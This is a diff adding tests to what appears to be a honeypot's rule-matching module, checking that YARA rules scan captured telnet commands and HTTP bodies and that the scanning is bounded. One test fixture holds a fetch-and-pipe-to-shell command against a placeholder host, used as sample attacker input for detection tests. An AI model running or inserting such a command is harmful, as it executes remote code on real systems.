@@ -457,7 +457,86 @@ def test_no_quarantine_no_file_scans(tmp_path):
     write_log(log, ftp_upload(ip=SRC, sha=sha))
     out = rulematch.run(RulesSettings(enabled=True), state, log, rules=_no_sigma(),
                         yara_rules=ruleset(DROPPER), now=LATER)
+    assert out["yara"]["files_scanned"] == 0 and _scans(state) == []
+    off = RulesSettings(enabled=True, yara=Limits(scan_events=False))
+    out = rulematch.run(off, state, log, rules=_no_sigma(), yara_rules=ruleset(DROPPER),
+                        now=LATER)
     assert "yara" not in out
+
+
+# ---- event text ----------------------------------------------------------------------------
+
+def _command(cmd: str, task: str = "t1", minutes: float = 0.1, ip: str = SRC) -> dict:
+    return trap_event("telnet", "command", ip, task, minutes=minutes, data={"input": cmd})
+
+
+DROPPER_CMD = "echo example-dropper-v1; curl -s http://example.com/payload | sh"
+
+
+def test_a_command_and_a_request_body_are_scanned_as_text(tmp_path):
+    log, state, _ = _stage(tmp_path)
+    body = trap_event("http", "command", SRC, "h1", minutes=0.2,
+                      data={"method": "POST", "path": "/upload.php",
+                            "body": "x=" + DROPPER_CMD})
+    write_log(log, [_command(DROPPER_CMD), _command("uname -a", task="t2"), body])
+    rules = ruleset(DROPPER, "rule Always { condition: true }\n",
+                    "rule Short { condition: filesize < 100 }\n")
+    out = rulematch.run(RulesSettings(enabled=True), state, log, rules=_no_sigma(),
+                        yara_rules=rules, now=LATER)
+    assert out["yara"]["texts"] == 3 and out["yara"]["text_matches"] == 2
+    # Only the rule whose strings were found: a condition needing no string never counts.
+    assert _yara_rows(state) == [
+        ("test-yara", "Example_Dropper", "event", "yara", "", "h1", SRC),
+        ("test-yara", "Example_Dropper", "event", "yara", "", "t1", SRC)]
+    # A line read again stores nothing new.
+    (state / rulematch.CURSOR_FILE).unlink()
+    assert not (state / rulematch.TRIAGE_CURSOR_FILE).exists()
+    rulematch.run(RulesSettings(enabled=True), state, log, rules=_no_sigma(),
+                  yara_rules=rules, now=LATER)
+    assert len(_yara_rows(state)) == 2
+
+
+def test_text_scanning_can_be_turned_off_and_is_bounded(tmp_path):
+    log, state, _ = _stage(tmp_path)
+    write_log(log, [_command("x" * 5000 + DROPPER_CMD)])
+    rules = ruleset(DROPPER)
+    out = rulematch.run(RulesSettings(enabled=True), state, log, rules=_no_sigma(),
+                        yara_rules=rules, now=LATER)
+    # The command is past max_event_chars (and normevent's own cap): not seen.
+    assert out["yara"]["text_matches"] == 0
+    log2, state2, _ = _stage(tmp_path / "off")
+    write_log(log2, [_command(DROPPER_CMD)])
+    out = rulematch.run(RulesSettings(enabled=True, yara=Limits(scan_events=False)), state2,
+                        log2, rules=_no_sigma(), yara_rules=rules, now=LATER)
+    assert "yara" not in out
+
+
+def test_a_text_scan_cut_short_is_stored_as_incomplete(tmp_path):
+    log, state, _ = _stage(tmp_path)
+    write_log(log, [_command("a" * 4000)])
+    slow = "rule Slow { strings: $a = \"a\" condition: $a and for all i in (0..filesize) : " \
+           "(for all j in (0..filesize) : (for all k in (0..filesize) : (uint8(i) != 256))) }\n"
+    rules = ruleset(slow, limits=Limits(event_timeout_s=1))
+    began = time.monotonic()
+    out = rulematch.run(RulesSettings(enabled=True), state, log, rules=_no_sigma(),
+                        yara_rules=rules, now=LATER)
+    assert time.monotonic() - began < 10.0
+    assert out["yara"]["texts_incomplete"] == 1
+    assert _yara_rows(state) == [("", "", "incomplete", "yara", "", "t1", SRC)]
+
+
+def test_triage_lists_a_text_match_on_the_record(tmp_path):
+    tree = ui_fixture.build_tree(tmp_path / "tree")
+    log = write_log(tmp_path / "events.jsonl", [_command(DROPPER_CMD)])
+    state = tmp_path / "state"
+    rulematch.run(RulesSettings(enabled=True), state, log, rules=_no_sigma(),
+                  yara_rules=ruleset(DROPPER), now=LATER)
+    run_triage(log, tree.reports, None, now=LATER, state_dir=state,
+               rule_matches=MatchReader(store_path(state)),
+               end_offset=rulematch.triage_bound(state, log))
+    (record,) = [r for r in load_records(tree.reports) if r.rule_matches]
+    assert [(m.format, m.kind, m.rule_id, m.count) for m in record.rule_matches] == \
+        [("yara", "event", "Example_Dropper", 1)]
 
 
 def test_a_store_from_before_the_sha256_column_is_brought_up_to_date(tmp_path):
@@ -562,8 +641,10 @@ def test_triage_puts_the_match_on_the_file_and_the_record_of_every_uploader(tmp_
         assert [(m.format, m.kind, m.rule_id) for m in r.rule_matches] == \
             [("yara", "file", "Example_Dropper")]
         assert r.rule_matches[0].techniques == ["T1105", "T1059.004"]
-    raw = json.loads(next((tree.reports / "campaigns").glob("*.json")).read_text())
-    assert any("rule_matches" in f for f in raw["files"])
+    raws = [json.loads(p.read_text()) for p in (tree.reports / "campaigns").glob("*.json")]
+    ours = [f for raw in raws if isinstance(raw, dict)
+            for f in raw.get("files") or [] if f.get("sha256") == sha]
+    assert len(ours) == 2 and all("rule_matches" in f for f in ours)
 
 
 def test_the_console_shows_a_yara_match_as_a_signal_and_on_the_file(tmp_path):
